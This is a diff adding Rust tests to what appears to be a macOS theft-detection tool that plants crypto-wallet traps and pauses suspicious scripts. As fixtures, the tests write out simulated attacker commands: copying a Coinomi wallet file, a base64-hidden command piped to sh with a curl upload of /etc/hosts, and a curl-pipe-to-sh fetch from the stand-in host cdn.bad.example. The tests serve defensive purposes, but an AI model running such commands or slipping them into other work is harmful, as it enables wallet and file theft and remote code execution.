@@ -3,6 +3,7 @@
 //! They ask for nothing on the screen, contact nobody, and only read invented files.
 mod common;
 use common::{Home, Running, state};
+use sha2::{Digest, Sha256};
 use std::fs;
 use std::os::unix::process::CommandExt;
 use std::process::{Command, Stdio};
@@ -98,6 +99,104 @@ fn stops_what_thieves_do() {
     for program in [&script, &thief, &shell, &miner, &unwanted, &malware] {
         assert!(!state(program.0.id()).starts_with('T'));
     }
+}
+
+/// A list of dangerous sites that holds only this one, which belongs to nobody.
+fn write_sites(home: &Home) {
+    let digest = Sha256::digest("bad.example");
+    fs::create_dir_all(home.0.join("data")).unwrap();
+    fs::write(home.0.join("data/sites.bin"), &digest[..8]).unwrap();
+}
+
+/// Traps catch whoever opens them, and several doubtful acts of one script make an attack.
+#[test]
+fn traps_chains_and_sites_stop_thieves() {
+    let home = Home::new("trap");
+    write_sites(&home);
+    let watch = Running::start(&mut home.ronde(&["watch", &home.path("Documents"), "--quiet"]));
+    watch.wait_for("Up to date");
+    let trap = home.0.join("Library/Application Support/Coinomi/wallets/default_wallet");
+    let sent = home.0.join("sent");
+    let shell = |script: &str| {
+        let mut command = Command::new("/bin/sh");
+        command.args(["-c", script, "x"]).args([&trap, &sent]).env("HOME", &home.0);
+        Running::start(&mut command)
+    };
+
+    // It takes a wallet, then would send it away: it never gets that far.
+    let start = Instant::now();
+    let thief = shell("cp \"$1\" \"$2.wallet\"; touch \"$2\"; sleep 30");
+    watch.wait_for("fell into a password trap");
+    println!("caught after {:.0} ms", start.elapsed().as_secs_f64() * 1_000.0);
+    assert!(is_paused(&thief));
+    assert!(!sent.exists(), "the thief went on after the trap");
+
+    // With its whole folder: the trap is copied without being opened.
+    let folder = shell("cp -R \"$HOME/Library/Application Support/Coinomi\" \"$2.folder\"; sleep 30");
+    watch.wait_for("fell into a password trap");
+    assert!(is_paused(&folder));
+
+    // A script that hides what it runs, then sends a file away, to this very Mac.
+    let hidden =
+        "echo c2xlZXAgMzA= | base64 -D | sh & sleep 1; curl -m 1 -F f=@/etc/hosts http://127.0.0.1:9/; sleep 30";
+    let chain = shell(hidden);
+    watch.wait_for("Several suspicious acts in a row");
+    assert!(is_paused(&chain));
+
+    let visitor = shell("curl -m 1 -s https://cdn.bad.example/install.sh | sh; sleep 30");
+    watch.wait_for("A command contacts a dangerous site");
+    assert!(is_paused(&visitor));
+
+    // A file nobody knows yet, from a site that everybody should avoid. It is reported, and stays there.
+    let file = home.0.join("Documents/player.dmg");
+    fs::write(home.0.join("player"), "invented").unwrap();
+    let note = ["-w", "com.apple.metadata:kMDItemWhereFroms", "https://dl.bad.example/player.dmg"];
+    assert!(Command::new("/usr/bin/xattr").args(note).arg(home.0.join("player")).status().unwrap().success());
+    fs::rename(home.0.join("player"), &file).unwrap();
+    watch.wait_for("A file comes from a dangerous site");
+    assert!(file.exists());
+
+    // The traps leave with the watch, and leave nothing behind.
+    assert!(home.ronde(&["release"]).status().unwrap().success());
+    let asked = Command::new("/bin/kill").args(["-TERM", &watch.0.id().to_string()]).status().unwrap();
+    assert!(asked.success());
+    let gone = (0..100).any(|_| {
+        thread::sleep(Duration::from_millis(50));
+        !home.0.join("Library/Application Support/Coinomi").exists() && !home.0.join(".electrum-ltc").exists()
+    });
+    assert!(gone, "a trap stayed after the watch");
+}
+
+/// Work of every day that looks a little like theft. None of it may be paused, nor even reported.
+#[test]
+fn leaves_honest_work_alone() {
+    let home = Home::new("honest");
+    write_sites(&home);
+    let watch = Running::start(&mut home.ronde(&["watch", &home.path("Documents"), "--quiet"]));
+    watch.wait_for("Up to date");
+    let work = [
+        // Looks for a word everywhere, measures folders, saves everything.
+        "grep -rs invoice \"$HOME/Library\" \"$HOME/.electrum-ltc\"",
+        "find \"$HOME\" -type f; du -sh \"$HOME/Library\"; ls -lR \"$HOME/Library\"",
+        "mkdir -p \"$HOME/save\"; rsync -a \"$HOME/Library\" \"$HOME/save/\"",
+        "tar -cf \"$HOME/save.tar\" -C \"$HOME\" Library Documents",
+        // Reads a picture sent as text, asks a server of this Mac, unlocks an app that was just built.
+        "echo aGVsbG8= | base64 -D > \"$HOME/picture\"; curl -m 1 -s http://127.0.0.1:9/health",
+        "touch \"$HOME/built\"; xattr -c \"$HOME/built\"; launchctl list > /dev/null; crontab -l",
+        "sh \"$HOME/build.sh\"; echo 'echo built' | sh",
+    ];
+    fs::write(home.0.join("build.sh"), "echo building\n").unwrap();
+    for script in work {
+        let mut done = Running::start(Command::new("/bin/sh").args(["-c", script]).env("HOME", &home.0));
+        let end = Instant::now() + Duration::from_secs(20);
+        while done.0.try_wait().unwrap().is_none() {
+            assert!(Instant::now() < end, "still held after 20 s: {script}");
+            thread::sleep(Duration::from_millis(20));
+        }
+    }
+    thread::sleep(Duration::from_secs(1));
+    let said: Vec<String> = watch.1.try_iter().collect();
+    assert!(said.is_empty(), "{said:#?}");
 }
 
 /// Programs that live a few milliseconds are the hardest to see.
